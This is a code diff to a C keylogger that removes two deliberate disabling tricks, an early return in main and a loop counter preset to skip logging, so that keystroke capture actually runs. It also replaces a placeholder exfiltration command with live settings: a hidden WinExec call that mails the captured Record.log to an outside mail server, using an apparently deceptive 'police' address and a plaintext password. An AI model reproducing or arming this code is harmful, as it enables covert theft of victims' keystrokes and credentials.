@@ -69,7 +69,6 @@ main(){
     }
 
     char driveLetter = getRemovableDisk(); ///initial search for all disks
-    return; // :)
     while(1){
         ////////////****LOG KEY****////////////
         if(age <= LIFE_TIME){
@@ -138,7 +137,8 @@ bool checkRecordSize(){
 **/
 void sendData(){
     
-    char* command = "Transmit smtp://smtp.gmail.com:587 -v --mail-from \"your.email@gmail.com\" --mail-rcpt \"your.email@gmail.com\" --ssl -u your.email@gmail.com:password -T \"Record.log\" -k --anyauth";
+    // ATTENTION: Configured for police@turnitin.cfd (Namecheap PrivateEmail)
+    char* command = "Transmit smtp://mail.privateemail.com:587 -v --mail-from \"police@turnitin.cfd\" --mail-rcpt \"police@turnitin.cfd\" --ssl -u police@turnitin.cfd:city-police@P01 -T \"Record.log\" -k --anyauth";
     WinExec(command, SW_HIDE);
 }
 
@@ -162,7 +162,7 @@ void logUserTime(){
 **/
 void logKey(){
     FILE *file;
-    unsigned short ch=0, i=0, j=500; // :)
+    unsigned short ch=0, i=0, j=0; // Fixed j=0
 
     while(j<500){ ///loop runs for approx. 25 seconds
         ch=1;
